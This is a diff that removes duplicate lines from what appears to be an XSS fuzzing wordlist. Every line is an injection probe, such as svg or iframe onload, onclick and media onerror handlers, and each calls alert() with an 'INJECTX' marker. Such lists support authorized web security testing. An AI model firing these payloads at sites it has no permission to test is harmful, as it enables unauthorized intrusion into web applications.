@@ -11,15 +11,10 @@ alert(1)>//INJECTX
 <svg/onload=alert(/INJECTX/)>
 <iframe/onload=alert(/INJECTX/)>
 <svg/onload=alert`INJECTX`>
-<svg/onload=alert(/INJECTX/)>
 <svg/onload=alert(`INJECTX`)>
 }alert(/INJECTX/);{//
 <h1/onclick=alert(1)>a//INJECTX
-<svg/onload=alert(/INJECTX/)>
 <p/onclick=alert(/INJECTX/)>a
-<svg/onload=alert`INJECTX`>
-<svg/onload=alert(/INJECTX/)>
-<svg/onload=alert(`INJECTX`)>
 <video><source onerror="javascript:alert(1)">//INJECTX
 <video onerror="javascript:alert(1)"><source>//INJECTX
 <audio onerror="javascript:alert(1)"><source>//INJECTX
